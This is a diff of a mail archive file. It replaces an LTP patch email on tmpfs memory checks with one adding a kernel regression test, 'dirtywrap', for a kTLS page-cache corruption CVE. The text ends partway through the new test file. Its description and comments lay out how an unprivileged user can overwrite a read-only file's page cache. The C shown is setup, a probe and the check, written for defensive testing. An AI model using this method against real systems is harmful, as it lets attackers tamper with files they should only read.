@@ -1,89 +1,99 @@
 Received: from picard.linux.it (picard.linux.it [213.254.12.146])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
-	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
+	 key-exchange X25519 server-signature ECDSA (prime256v1))
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 3C981606A32D
-	for <ltp@archiver.kernel.org>; Fri, 18 Dec 2026 14:31:30 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id DD45C606A32D
+	for <ltp@archiver.kernel.org>; Fri, 18 Dec 2026 14:51:07 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (1024-bit key, unprotected) header.d=lists.linux.it header.i=@lists.linux.it header.a=rsa-sha256 header.s=picard header.b=IidJWNwf;
-	dkim=fail reason="signature verification failed" (2048-bit key, unprotected) header.d=google.com header.i=@google.com header.a=rsa-sha256 header.s=20260707 header.b=IJLDIi/G
+	dkim=pass (1024-bit key, unprotected) header.d=lists.linux.it header.i=@lists.linux.it header.a=rsa-sha256 header.s=picard header.b=KnV68/Wh;
+	dkim=fail reason="signature verification failed" (2048-bit key) header.d=suse.com header.i=@suse.com header.a=rsa-sha256 header.s=google header.b=SlK2RzAZ
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/simple; d=lists.linux.it;
- i=@lists.linux.it; q=dns/txt; s=picard; t=1797604288; h=date :
- mime-version : message-id : to : subject : list-id : list-unsubscribe
- : list-archive : list-post : list-help : list-subscribe : from :
- reply-to : cc : content-type : content-transfer-encoding : sender :
- from; bh=N0UxnMfH79chh30R1YKriEjd09CZOEbd/Irj6lwa1wk=;
- b=IidJWNwfGpH/JcJnNJyqnsVtpBPUgSiRJDzlpCjvJjjWTF5bKgilJuOXkYkQakIvMtjY+
- a4steAGANFUiIWMGWKyV0Ah9bGEj9WfM+rwqSLsi0934L+iJf+1yhHg8Xyw2HwSzL0yekdL
- /I/yuCOv3G3tVZN+CwXYlGqQRXNBBnk=
+ i=@lists.linux.it; q=dns/txt; s=picard; t=1797605466; h=to : date :
+ message-id : mime-version : subject : list-id : list-unsubscribe :
+ list-archive : list-post : list-help : list-subscribe : from :
+ reply-to : content-type : content-transfer-encoding : sender : from;
+ bh=ekVreuJ7xfxLAsCfEuAR0mpvX/J1NqGDSPjk7dF8Oxs=;
+ b=KnV68/WhdyvpTC8c+krvKtuU+6BkS/OtV5uXBBpla33GzVGwZeIrsE6GP/5z8RbL8kQOm
+ GuuBi9gT16CYMXS5LhOCoy7CAfgppC5iBwwacFgK/w2cdEJBCjzQhj5tX/mzWfi/okVB6nD
+ VIHJGofo0y5yprENlH7vZiF3E12ZuMM=
 Received: from picard.linux.it (localhost [IPv6:::1])
-	by picard.linux.it (Postfix) with ESMTP id 47BB73C2AF4
-	for <ltp@archiver.kernel.org>; Fri, 18 Dec 2026 15:31:28 +0100 (CET)
-Received: from in-3.smtp.seeweb.it (in-3.smtp.seeweb.it
- [IPv6:2001:4b78:1:20::3])
+	by picard.linux.it (Postfix) with ESMTP id 6379C3E8DF6
+	for <ltp@archiver.kernel.org>; Fri, 18 Dec 2026 15:51:06 +0100 (CET)
+Received: from in-4.smtp.seeweb.it (in-4.smtp.seeweb.it
+ [IPv6:2001:4b78:1:20::4])
  (using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
  key-exchange X25519 server-signature ECDSA (secp384r1))
  (No client certificate requested)
- by picard.linux.it (Postfix) with ESMTPS id 6420A3C2AF4
- for <ltp@lists.linux.it>; Fri, 18 Dec 2026 15:31:08 +0100 (CET)
-Received: from mail-oo1-xc48.google.com (mail-oo1-xc48.google.com
- [IPv6:2607:f8b0:4864:20::c48])
+ by picard.linux.it (Postfix) with ESMTPS id 4C0C13C2AF4
+ for <ltp@lists.linux.it>; Fri, 18 Dec 2026 15:50:47 +0100 (CET)
+Received: from mail-wr1-x430.google.com (mail-wr1-x430.google.com
+ [IPv6:2a00:1450:4864:20::430])
  (using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
  key-exchange X25519 server-signature RSA-PSS (2048 bits) server-digest SHA256)
  (No client certificate requested)
- by in-3.smtp.seeweb.it (Postfix) with ESMTPS id B308B1A00EE8
- for <ltp@lists.linux.it>; Fri, 18 Dec 2026 15:31:07 +0100 (CET)
-Received: by mail-oo1-xc48.google.com with SMTP id
- 006d021491bc7-72052d56fbbso2395082eaf.2
- for <ltp@lists.linux.it>; Fri, 18 Dec 2026 06:31:07 -0800 (PST)
+ by in-4.smtp.seeweb.it (Postfix) with ESMTPS id 34E111000939
+ for <ltp@lists.linux.it>; Fri, 18 Dec 2026 15:50:46 +0100 (CET)
+Received: by mail-wr1-x430.google.com with SMTP id
+ ffacd0b85a97d-4ec2361c706so1242793f8f.3
+ for <ltp@lists.linux.it>; Fri, 18 Dec 2026 06:50:46 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
- d=google.com; s=20260707; t=1797604266; x=1798209066; darn=lists.linux.it;
- h=content-type:cc:to:from:subject:message-id:mime-version:date:from
- :to:cc:subject:date:message-id:reply-to:content-type;
- bh=9/L6rGovNZlHS+6wiPnRbZrzzP85NUvsX6Oqr8fbgtE=;
- b=IJLDIi/GVpq4gEbmQ/gAr5LvLZ4BFi/9Dwf65HUekx9ySshxHug052lG19Ho8zjAQI
- iRJMwrE55B7/M3wenmEF4ArNQ1CxId3hcxQbpbTV4qAAZBPg+JkFv7X9qBFRIW3QUUnE
- 4bm08Bc/9uzrXa8V5T7YiycV0suMLAF3A50B2Z36o0Iy5YCzDCA/DV/udBGtjo+aF+qN
- TTotpcd1n47VKQthqr77/dSQF0k3bE2PIgb0nKxJVto4LgbiwNxxzUHBIaGodnEhe72v
- AYcfSV1kTP3Wb+ZZ57nq/g24dJFeWrnX8DkP+RZvPqzlCcSCsd15PkVp+xlOaaXVM+8Q
- I6pA==
+ d=suse.com; s=google; t=1797605445; x=1798210245; darn=lists.linux.it;
+ h=content-transfer-encoding:mime-version:message-id:date:subject:to
+ :from:from:to:cc:subject:date:message-id:reply-to:content-type;
+ bh=QMyFdw9pV7kuxmXmCB47Eu9n7V9DtjUwVQ/+EAzCbEE=;
+ b=SlK2RzAZFV2+4W1e9Szh2/jhWljRr5bqPMe1VNx04ZdiRXmPbAFBCx5tD3A7m4dZgr
+ nJYN84+oLA9Wdvg8av9YJj/Rhg7KvuMZbxi+KM0+pN0rpAZLIwudzYa08c9ma369ponV
+ 5epyAmjFJVocBcgohYAiV2v7i0S0nd/2OCzurf2eFEbzb0EWM/vCGNTm4ICM+FZE0M7h
+ /BnBdhs8pwrQf6cvyPKok/qMpYofhrq0IoxdRBEOwbyS7VUlYT+MJw5M7t0lnCDG22da
+ x6BtNcbdWXkonRoEA5J5dq1WVPl2MmPQc9ny0iUIoiIipkBGI5C7hyBcOvEUjIfpj9Dn
+ 75yw==
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
- d=1e100.net; s=20260707; t=1797604266; x=1798209066;
- h=content-type:cc:to:from:subject:message-id:mime-version:date
- :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
- :content-type;
- bh=9/L6rGovNZlHS+6wiPnRbZrzzP85NUvsX6Oqr8fbgtE=;
- b=AxnvJTeQrQMx8XdgMOsItqwEf5ii9s80Qz3XnSgKqLfCbYCmBkgS1UVeLg2OfxzTEg
- GiXQ2DwJc5Jt5Q/TarlbQ3dtG8ZF5DmWIDHHSupU4+5dZOUj+QioSmARQix84tzBsGqR
- JcjeQey2cHglmG0dTsQRbUSsYzNGTdc/Y00QDq6djWLCLdlXdV6HKJ4VtIeRMt+6aKo2
- uhgBoOEdlx/UamrsNoph54sHzAS7TDlqC5DrCrYplCpS1lenVSB6tGkvsw72VLCFSjKd
- T38DS7tNclOc3tY4cGKlUewxnuckVK1jjfvdPmaQVmt4inubh7skAxCZqL3NOFHfraux
- sFKQ==
-X-Gm-Message-State: AB4q+uHzvAdIaLK+Uz3jyANd6/bO4nEkjq6M31Nmdd9Zj88FitP+QZKz
- wNu4ieavg3o/lluNvGgy7wsEYBCrKmIQrUaNW3bZRySumvyJTE4q5h627xyf7jQi9uZ87MwcIkv
- qnqgAxUdLVFgTAsnc57fjEYsXa8aSx/lrUO/om+bUHCbTrY337JB5xnrRJNPhIXzzJ2nnhw7lRT
- ov7Y3Dl8MQ7Y0GSzEyWtHgQU4CxQ==
-X-Received: from oablo18.prod.google.com
- ([2002:a05:6870:d372:b0:4a9:9e93:8ee0])
- (user=wakel job=prod-delivery.src-stubby-dispatcher) by
- 2002:a05:6820:3385:20b0:71d:804:2aa9
- with SMTP id 006d021491bc7-72a2c17cb6dmr978837eaf.65.1797604265846; Fri, 18
- Dec 2026 06:31:05 -0800 (PST)
-Date: Fri, 18 Dec 2026 14:31:02 +0000
-X-Archived-By: <archiver.kernel.org>
-Mime-Version: 1.0
-X-Mailer: git-send-email 2.98.0.rc1.299.g237ac43ce3-goog
-Message-ID: <20261218143102.938600-1-wakel@google.com>
+ d=1e100.net; s=20260707; t=1797605445; x=1798210245;
+ h=content-transfer-encoding:mime-version:message-id:date:subject:to
+ :from:x-gm-gg:x-gm-message-state:from:to:cc:subject:date:message-id
+ :reply-to:content-type;
+ bh=QMyFdw9pV7kuxmXmCB47Eu9n7V9DtjUwVQ/+EAzCbEE=;
+ b=mQa+tYOhzBCqsA7Dlhbbsom1045+C3xD7jHYV5cl2zOD5mdx/GF+5w7cuW4YAC+R3U
+ GhZTT6L0KpdamD6xcf/5ee/zpRWyjTaYe4kStlNO++lrUXmFTXo8zMY84O2goMgQcpNO
+ sSEgq/3+hCaaFwQr/Otvt8GfUnWPQDWDFsQkZ8BrrwHzIxUBSVoITyo1Z1+vSjzhPAO0
+ RIxvMDQEWUdC+q/S7uLgIzkTGP3JkGbr8y29IqLH0ppMj+RYt6nQMzQU3Fvxc621lsxo
+ NiUijBBLx1G/rwd9hgm+VAKJWRGSHLhu90roHl+GtuANCvx4Xzu3JAxxygc6PDaY1qo8
+ 89ew==
+X-Gm-Message-State: AB4q+uEEDo29aXxjy8PYGtMe5c8pRQCvSzTtWorNS8pLisoD3Q4tN9o4
+ ughT1zz8nhfJ6a8209qxO5q6QQGLfHHvLc/uewsqkNy0JVrQQCxUItTeeYK6Rr0kEE1kv/6gNGV
+ F7Ad3cvk=
+X-Gm-Gg: AZFdTZd0zEmHsad5LadwgUUedhnOXQWvOK8o80GpteHifHJy9ZgaFRf/zzWAQqRwb+S
+ oCs0uGSWJue6/cK9xf5OPvE+a6Ih7kd7wIEC+wpc1j8Klqhhm59MiDjyfv0KbGyjjbMp34HEZFG
+ IJliPbnwDl17wIvmT8CEO9A9i4krtMEeI1AoCBTs5tCIfubhr6DYhQ0xD1VGGFNdYnADBZQDwYG
+ lkiAUpdq+nUpyKRyShn/PGHnHePfWCkugCfiBbtZGuG7JUrpf0BB92XxT1DSmPS7rH3Iz3ASJmT
+ NrCU4OFNiR/o1H6GhjmLCW0PDtudaj5WgCjRRtvH5jmuPlzQIxAOSZRt27BtBbYX13ZC350z7fn
+ ZYHkV4mFVo4Z4sYgktThTuz8SI63o1Gk+TPcdW/VePbj9bjm2JFBSQMiy2YZPm0ETYkHklk10Q7
+ PPQOv0DqueD+yN8WzehWGbq1M6x9yRhzbDugQK+f+F9XDLFmJeZvt8C41vhyvx6tkWOrY86ce6I
+ vjXkC4D7MhdOAhoWCbQ3v4TOkD0r5edcPM/kDP6lc2u46cHEOjMg5aBVUKPYaeldyIonXCYvk2H
+ XEaIkm04IqgG8bDg8fEtf6pUL+gM/XILZowpdQHtXsefM3QpvtQEhRHJH7MjOWNGk52Dxvo=
+X-Received: by 2002:a5d:5d85:0:b0:4e5:1d33:66b7 with SMTP id
+ ffacd0b85a97d-4ec1d6a4e11mr9409457f8f.34.1797605444947; 
+ Fri, 18 Dec 2026 06:50:44 -0800 (PST)
+Received: from localhost ([176.114.240.8]) by smtp.gmail.com with ESMTPSA id
+ ffacd0b85a97d-4ea5c327725sm20416513f8f.33.2026.12.18.06.50.44
+ for <ltp@lists.linux.it>
+ (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+ Fri, 18 Dec 2026 06:50:44 -0800 (PST)
 To: ltp@lists.linux.it
+Date: Fri, 18 Dec 2026 15:50:44 +0100
+Message-ID: <20261218145044.786915-1-avinesh.kumar@suse.com>
+X-Mailer: git-send-email 2.56.1
+X-Archived-By: <archiver.kernel.org>
+MIME-Version: 1.0
 X-Spam-Status: No, score=-19.1 required=3.0 tests=BAYES_00,DKIM_SIGNED,
 	DKIM_VALID,DKIM_VALID_AU,DKIM_VALID_EF,INCLUDES_CR_TRAILER,
 	INCLUDES_PATCH,MAILING_LIST_MULTI,SPF_HELO_PASS,SPF_PASS,
 	USER_AGENT_GIT autolearn=ham autolearn_force=no version=4.0.1
 X-Spam-Checker-Version: SpamAssassin 4.0.1 (2024-03-26) on
 	aws-us-west-2-korg-listserv-alma10-1
-X-Virus-Scanned: clamav-milter 1.0.9 at in-3.smtp.seeweb.it
+X-Virus-Scanned: clamav-milter 1.0.9 at in-4.smtp.seeweb.it
 X-Virus-Status: Clean
-Subject: [LTP] [PATCH] lib: Check tmpfs memory requirements after mounting
+Subject: [LTP] [PATCH] cve: Add Dirty Wrap kTLS page-cache corruption test
 X-BeenThere: ltp@lists.linux.it
 X-Mailman-Version: 2.1.29
 Precedence: list
@@ -93,131 +103,693 @@ List-Post: <mailto:ltp@lists.linux.it>
 List-Help: <mailto:ltp-request@lists.linux.it?subject=help>
 List-Subscribe: <https://lists.linux.it/listinfo/ltp>,
  <mailto:ltp-request@lists.linux.it?subject=subscribe>
-From: Wake Liu via ltp <ltp@lists.linux.it>
-Reply-To: Wake Liu <wakel@google.com>
-Cc: Wake Liu <wakel@google.com>
+From: Avinesh Kumar via ltp <ltp@lists.linux.it>
+Reply-To: Avinesh Kumar <avinesh.kumar@suse.com>
 Content-Type: text/plain; charset="us-ascii"
 Content-Transfer-Encoding: 7bit
 Sender: "ltp" <ltp-bounces+ltp=archiver.kernel.org@lists.linux.it>
 
-Now that mnt_data can override the default tmpfs size (e.g. with size=
-or nr_blocks=), the MemAvailable check and the "Limiting tmpfs size"
-message in limit_tmpfs_mount_size() still use the library default
-(32MB when .dev_min_size is unset) rather than the size that actually
-gets mounted.
+Add a reproducer for CVE-2026-145930 ("Dirty Wrap"), a kTLS bug that
+lets an unprivileged user overwrite the page cache of a file it can
+only read. A send() after splice() may write into the spliced pages
+because the splice path leaves the record's copy cursor in a state that
+sk_msg_clone() does not account for when it coalesces the cloned range
+with the last ring entry.
 
-For example, inode01 with nr_blocks=8192 mounts a 128MB tmpfs on 16KB
-pages and a 512MB one on 64KB pages, yet the check only requires 64MB
-MemAvailable and the log says 32MB, which defeats the 2x MemAvailable
-guard added in commit 21c8759f445f ("lib: adjust the tmpfs size
-according to .dev_min_size and MemAvailable").
+The test splices a private root-owned 0444 file into a kTLS record,
+forces the coalescing with a 16-byte splice (the AEAD tag size) and
+checks whether the following send() modifies the file's page cache.
+The file is fsynced before the attack so the corrupted page is never
+dirty and cannot be written back to disk.
 
-Rename limit_tmpfs_mount_size() to prepare_tmpfs_mount_options(), which
-now only builds the mount options, and move the message and the check
-into a new check_tmpfs_memory_requirements() called right after the
-mount, once context->mntpoint_mounted is set, so that do_cleanup()
-unmounts tmpfs on TCONF. Mounting an empty tmpfs does not allocate data
-pages, and querying the mounted filesystem with SAFE_STATVFS() covers
-the default size=, an explicit size= (including percentages) and
-nr_blocks= without parsing mnt_data. Unlimited mounts (f_blocks == 0)
-are not checked.
+Kernels with splice_to_socket() (v6.5 and newer) are triggered
+deterministically. On older kernels the record is closed at the end of
+the splice, so the same ring layout is built by racing a helper thread's
+send() against the splice page feeds. A runtime probe of the record-open
+behaviour selects the trigger. The race can lose even on a vulnerable
+kernel, and on older kernels a lost race cannot be told apart from a
+fixed one, so a race run without a hit passes after the runtime budget
+and reports the remaining uncertainty only as a debug message.
 
-Compare size_kb against available_kb / 2 to avoid a potential overflow
-and report both the available memory and the tmpfs size in the TCONF
-message to ease diagnosis.
+The test needs root only to create the target file; the attack itself
+runs as the nobody user.
 
-Suggested-by: Li Wang <li.wang@linux.dev>
-Signed-off-by: Wake Liu <wakel@google.com>
+Fixed by 80a141905909 ("tls: set the copy cursor before cloning
+plaintext") in v7.4-rc6.
+
+Signed-off-by: Avinesh Kumar <avinesh.kumar@suse.com>
 ---
-Based on Petr Vorel's series ("lib: Allow mnt_data to override default
-tmpfs size"):
-https://lore.kernel.org/ltp/20261216124254.76970-1-pvorel@suse.cz/T/#t
+ runtest/cve               |   1 +
+ testcases/cve/.gitignore  |   1 +
+ testcases/cve/Makefile    |   2 +-
+ testcases/cve/dirtywrap.c | 602 ++++++++++++++++++++++++++++++++++++++
+ 4 files changed, 605 insertions(+), 1 deletion(-)
+ create mode 100644 testcases/cve/dirtywrap.c
 
-Tested on x86_64 (4KB pages): inode01 on tmpfs, and the size=,
-nr_blocks= and size=N% overrides, including the TCONF path.
-
- lib/tst_test.c | 33 ++++++++++++++++++++++++++-------
- 1 file changed, 26 insertions(+), 7 deletions(-)
-
-diff --git a/lib/tst_test.c b/lib/tst_test.c
-index eb8003436..2fcdb785d 100644
---- a/lib/tst_test.c
-+++ b/lib/tst_test.c
-@@ -1257,7 +1257,7 @@ int tst_creat_unlinked(const char *path, int flags, mode_t mode)
- 	return fd;
- }
+diff --git a/runtest/cve b/runtest/cve
+index 0fe25cd83..3d58834a1 100644
+--- a/runtest/cve
++++ b/runtest/cve
+@@ -88,6 +88,7 @@ cve-2023-1829 tcindex01
+ cve-2023-0461 setsockopt10
+ cve-2023-31248 nft02
+ cve-2023-52879 fanotify25
++cve-2026-145930 dirtywrap
+ cve-2026-43499 ghostlock
+ cve-2026-53362 setsockopt11
+ cve-2026-64600 refluxfs
+diff --git a/testcases/cve/.gitignore b/testcases/cve/.gitignore
+index 58246fd2d..eff7d7ff6 100644
+--- a/testcases/cve/.gitignore
++++ b/testcases/cve/.gitignore
+@@ -20,3 +20,4 @@ ghostlock
+ pwnescape
+ refluxfs
+ sctphantom
++dirtywrap
+diff --git a/testcases/cve/Makefile b/testcases/cve/Makefile
+index c7c160a1b..7e4b44c92 100644
+--- a/testcases/cve/Makefile
++++ b/testcases/cve/Makefile
+@@ -9,7 +9,7 @@ CFLAGS			+= -D_GNU_SOURCE
  
--static const char *limit_tmpfs_mount_size(const char *mnt_data,
-+static const char *prepare_tmpfs_mount_options(const char *mnt_data,
- 		char *buf, size_t buf_size, const char *fs_type)
- {
- 	unsigned int tmpfs_size;
-@@ -1270,20 +1270,38 @@ static const char *limit_tmpfs_mount_size(const char *mnt_data,
- 	else
- 		tmpfs_size = tdev.size;
+ stack_clash:	CFLAGS += -fno-optimize-sibling-calls -Wno-infinite-recursion
  
--	if ((tst_available_mem() / 1024) < (tmpfs_size * 2))
--		tst_brk(TCONF, "No enough memory for tmpfs use");
--
- 	/* Put the default first so that test supplied mnt_data can override it */
- 	if (mnt_data)
- 		snprintf(buf, buf_size, "size=%uM,%s", tmpfs_size, mnt_data);
- 	else
- 		snprintf(buf, buf_size, "size=%uM", tmpfs_size);
+-cve-2014-0196 cve-2016-7117 cve-2017-2671 cve-2017-17052 cve-2017-17053 ghostlock refluxfs:  CFLAGS += -pthread
++cve-2014-0196 cve-2016-7117 cve-2017-2671 cve-2017-17052 cve-2017-17053 ghostlock refluxfs dirtywrap:  CFLAGS += -pthread
+ cve-2014-0196 cve-2016-7117 cve-2017-2671:  LDLIBS += -lrt
  
--	tst_res(TINFO, "Limiting tmpfs size to %uMB", tmpfs_size);
--
- 	return buf;
- }
- 
-+static void check_tmpfs_memory_requirements(const char *fs_type)
+ ifneq ($(ANDROID),1)
+diff --git a/testcases/cve/dirtywrap.c b/testcases/cve/dirtywrap.c
+new file mode 100644
+index 000000000..f8ee5cffc
+--- /dev/null
++++ b/testcases/cve/dirtywrap.c
+@@ -0,0 +1,602 @@
++// SPDX-License-Identifier: GPL-2.0-or-later
++/*
++ * Copyright (c) 2026 Avinesh Kumar <avinesh.kumar@suse.com>
++ */
++
++/*\
++ * CVE-2026-145930
++ *
++ * Test for Dirty Wrap, a page cache corruption in the software kTLS send
++ * path. A TLS record is built from a ring of scatter-gather entries. Entries
++ * added by :manpage:`splice(2)` point directly at pages the caller may only
++ * read, for example page cache pages of a read-only file.
++ *
++ * :manpage:`send(2)` clones space from the record's encryption buffer into
++ * the ring before copying. ``sk_msg_clone()`` grows the last entry instead
++ * of adding a new one when the cloned range is contiguous with it. The copy
++ * starts at the record's copy cursor, which the splice path left on an empty
++ * slot, so the payload wraps around the ring and is written into the first
++ * entry: the spliced file page.
++ *
++ * The test reproduces the write with a private root-owned read-only file and
++ * checks whether its page cache content changed. Root is needed only to
++ * create the target file; the corruption is triggered as the ``nobody`` user.
++ *
++ * Introduced in v4.20 by d829e9c4112b ("tls: convert to generic sk_msg
++ * interface") and fixed in v7.4-rc6 by 80a141905909 ("tls: set the copy
++ * cursor before cloning plaintext").
++ *
++ * The deterministic trigger needs ``splice_to_socket()``, which appeared in
++ * v6.5. On older kernels :manpage:`splice(2)` feeds the pipe page by page
++ * through ``sendpage`` and the record may be closed at the end of the
++ * splice, so the test also has a race trigger that builds the same ring
++ * layout with a plain :manpage:`send(2)`. A runtime probe of the record-open
++ * behaviour picks the trigger, so kernels that differ from either model
++ * still work.
++ *
++ * [Algorithm]
++ *
++ * - Create a file filled with a known pattern, flush it with
++ *   :manpage:`fsync(2)` so the page is clean, then make it mode 0444. The
++ *   clean page is important: the bug does not mark it dirty, so it can
++ *   never be written back to disk.
++ * - Probe whether :manpage:`splice(2)` with ``SPLICE_F_MORE`` keeps a kTLS
++ *   record open by inspecting the first TLS record header.
++ * - Drop to the ``nobody`` user and reopen the file read-only.
++ * - If the record stays open, splice the first bytes of the file into a kTLS
++ *   record with ``SPLICE_F_MORE``, splice exactly the AEAD tag size from a
++ *   socket pair, and send the payload with ``MSG_MORE``.
++ * - Otherwise, race a helper thread's :manpage:`send(2)` against a splice of
++ *   the same shape: the helper opens the record with one ``MSG_MORE`` byte,
++ *   the main thread queues the file page, ``16 - len`` filler bytes and one
++ *   byte of a user page in a pipe, then splices them while the helper sends
++ *   ``len + 1`` bytes with ``MSG_MORE``, so that the send can land between
++ *   the two page feeds.
++ * - Flush the record, drain the socket and read the file back. Any
++ *   difference from the original pattern means the kernel is vulnerable.
++ *
++ * The race can lose even on a vulnerable kernel, and on kernels older than
++ * v6.5 a lost race cannot be told apart from a fixed one, so a race run
++ * without a hit passes after a fixed runtime and only mentions the remaining
++ * uncertainty as a debug message.
++ */
++
++#ifndef _GNU_SOURCE
++#define _GNU_SOURCE
++#endif
++
++#include <netinet/in.h>
++#include <pthread.h>
++#include <pwd.h>
++#include <sched.h>
++#include <sys/types.h>
++#include <unistd.h>
++
++#include "tst_test.h"
++#include "tst_net.h"
++#include "tst_safe_prw.h"
++#include "tst_safe_pthread.h"
++#include "lapi/splice.h"
++#include "lapi/tcp.h"
++#include "lapi/vmsplice.h"
++
++#ifdef HAVE_LINUX_TLS_H
++
++#include <linux/tls.h>
++
++#define TEST_FILE	"dirtywrap"
++#define FILE_SIZE	4096
++#define FIRST_LEN	64
++#define FILLER_LEN	TLS_CIPHER_AES_GCM_128_TAG_SIZE
++#define PATTERN		0xa5
++#define PAYLOAD		0x41
++#define MAX_ATTEMPTS	16
++#define TLS_HEADER_LEN	5
++#define RACE_MAX_LEN	(FILLER_LEN - 1)
++#define RACE_RUNTIME	60
++#define RACE_DUMMY	0x90
++
++enum {
++	STEP_IDLE = 0,
++	STEP_OPEN,
++	STEP_OPENED,
++	STEP_SEND,
++	STEP_SENT,
++};
++
++/*
++ * The zero key material is irrelevant: the record is corrupted on purpose
++ * and never decrypted.
++ */
++static struct tls12_crypto_info_aes_gcm_128 crypto_info = {
++	.info = {
++		.version = TLS_1_2_VERSION,
++		.cipher_type = TLS_CIPHER_AES_GCM_128,
++	},
++};
++
++static int file_fd = -1;
++static int tls_fd = -1;
++static int pipe_fd[2] = {-1, -1};
++static int pair_fd[2] = {-1, -1};
++
++/* Set by the record-open probe when the deterministic trigger cannot work. */
++static int race_mode;
++
++/* Shared state of the race trigger, driven by tst_atomic handshakes. */
++static pthread_t helper_thread;
++static int helper_started;
++static tst_atomic_t helper_step;
++static tst_atomic_t helper_ready;
++static tst_atomic_t helper_stop;
++static int helper_send_error;
++static unsigned char helper_payload[RACE_MAX_LEN + 1];
++static size_t helper_payload_len;
++static int main_cpu = -1;
++static int helper_cpu = -1;
++
++static void close_fds(void)
 +{
-+	struct statvfs st;
-+	unsigned long long size_kb, available_kb;
++	if (tls_fd != -1)
++		SAFE_CLOSE(tls_fd);
 +
-+	if (strcmp(fs_type, "tmpfs"))
-+		return;
++	if (pipe_fd[0] != -1)
++		SAFE_CLOSE(pipe_fd[0]);
 +
-+	SAFE_STATVFS(tst_test->mntpoint, &st);
++	if (pipe_fd[1] != -1)
++		SAFE_CLOSE(pipe_fd[1]);
 +
-+	/* size=0 or nr_blocks=0 means unlimited */
-+	if (!st.f_blocks)
-+		return;
++	if (pair_fd[0] != -1)
++		SAFE_CLOSE(pair_fd[0]);
 +
-+	size_kb = (unsigned long long)st.f_blocks * (st.f_frsize / 1024);
-+	tst_res(TINFO, "Limiting tmpfs size to %lluMB", size_kb / 1024);
-+
-+	available_kb = tst_available_mem();
-+	if (size_kb > available_kb / 2)
-+		tst_brk(TCONF, "Not enough memory: %llu KiB available for a %llu KiB tmpfs (2x required)",
-+			available_kb, size_kb);
++	if (pair_fd[1] != -1)
++		SAFE_CLOSE(pair_fd[1]);
 +}
 +
- static const char *get_device_name(const char *fs_type)
- {
- 	if (!strcmp(fs_type, "tmpfs"))
-@@ -1312,13 +1330,14 @@ static void prepare_device(struct tst_fs *fs)
- 	}
- 
- 	if (tst_test->mount_device) {
--		mnt_data = limit_tmpfs_mount_size(fs->mnt_data,
-+		mnt_data = prepare_tmpfs_mount_options(fs->mnt_data,
- 				buf, sizeof(buf), tdev.fs_type);
- 
- 		SAFE_MOUNT2(get_device_name(tdev.fs_type), tst_test->mntpoint,
- 				tdev.fs_type, fs->mnt_flags, mnt_data,
- 				&tdev.is_fuse, fs->mount_check_support);
- 		context->mntpoint_mounted = 1;
-+		check_tmpfs_memory_requirements(tdev.fs_type);
- 	}
- }
- 
-
-base-commit: d90689d4d97080d4094c52f9e0e41c4c0bb85b0e
-prerequisite-patch-id: e7551d44650e58dfeca78fa7192e7b86a73d9664
-prerequisite-patch-id: 57fae73751263983fb7075e3d0f8db16a3d685de
++/* A loopback TCP socket connected to itself, with kTLS TX enabled. */
++static int create_tls_socket(void)
++{
++	struct sockaddr_in addr;
++	socklen_t addrlen = sizeof(addr);
++	int fd;
++
++	fd = SAFE_SOCKET(AF_INET, SOCK_STREAM, 0);
++
++	tst_init_sockaddr_inet(&addr, "127.0.0.1", 0);
++	SAFE_BIND(fd, (struct sockaddr *)&addr, sizeof(addr));
++	SAFE_GETSOCKNAME(fd, (struct sockaddr *)&addr, &addrlen);
++	SAFE_CONNECT(fd, (struct sockaddr *)&addr, sizeof(addr));
++
++	if (setsockopt(fd, SOL_TCP, TCP_ULP, "tls", sizeof("tls") - 1) == -1) {
++		if (errno == ENOENT)
++			tst_brk(TCONF | TERRNO,
++				"kTLS is not available, is the tls module loaded?");
++
++		tst_brk(TBROK | TERRNO, "setsockopt(TCP_ULP, tls) failed");
++	}
++
++	SAFE_SETSOCKOPT(fd, SOL_TLS, TLS_TX, &crypto_info,
++			sizeof(crypto_info));
++
++	return fd;
++}
++
++/*
++ * Verify that splice(..., SPLICE_F_MORE) keeps a kTLS record open. The first
++ * TLS record starts with the spliced bytes only if the splice closed the
++ * record, and also contains the later send() payload if it stayed open.
++ */
++static void select_trigger(void)
++{
++	unsigned char header[TLS_HEADER_LEN];
++	unsigned char buf[FIRST_LEN];
++	size_t record_len;
++
++	tls_fd = create_tls_socket();
++	SAFE_PIPE(pipe_fd);
++
++	memset(buf, 'P', sizeof(buf));
++	SAFE_WRITE(SAFE_WRITE_ALL, pipe_fd[1], buf, sizeof(buf));
++	SAFE_SPLICE(pipe_fd[0], NULL, tls_fd, NULL, sizeof(buf),
++		    SPLICE_F_MORE);
++	SAFE_SEND(1, tls_fd, buf, sizeof(buf), MSG_MORE);
++	SAFE_SEND(1, tls_fd, "Z", 1, 0);
++
++	SAFE_RECV(TLS_HEADER_LEN, tls_fd, header, sizeof(header),
++		  MSG_WAITALL);
++
++	record_len = ((size_t)header[TLS_HEADER_LEN - 2] << 8) |
++		     header[TLS_HEADER_LEN - 1];
++
++	close_fds();
++
++	if (record_len <= sizeof(buf) + TLS_CIPHER_AES_GCM_128_IV_SIZE +
++			 TLS_CIPHER_AES_GCM_128_TAG_SIZE) {
++		tst_res(TINFO,
++			"splice() closes the kTLS record, using the race trigger");
++		race_mode = 1;
++	}
++}
++
++static int check_file(void)
++{
++	unsigned char orig[FILE_SIZE];
++	unsigned char readback[FILE_SIZE];
++	size_t pos;
++
++	memset(orig, PATTERN, sizeof(orig));
++	SAFE_PREAD(1, file_fd, readback, sizeof(readback), 0);
++
++	if (!memcmp(readback, orig, sizeof(orig)))
++		return 0;
++
++	for (pos = 0; pos < sizeof(orig); pos++) {
++		if (readback[pos] != orig[pos])
++			break;
++	}
++
++	tst_res(TFAIL,
++		"page cache of read-only file modified at offset %zu (CVE-2026-145930)",
++		pos);
++
++	return 1;
++}
++
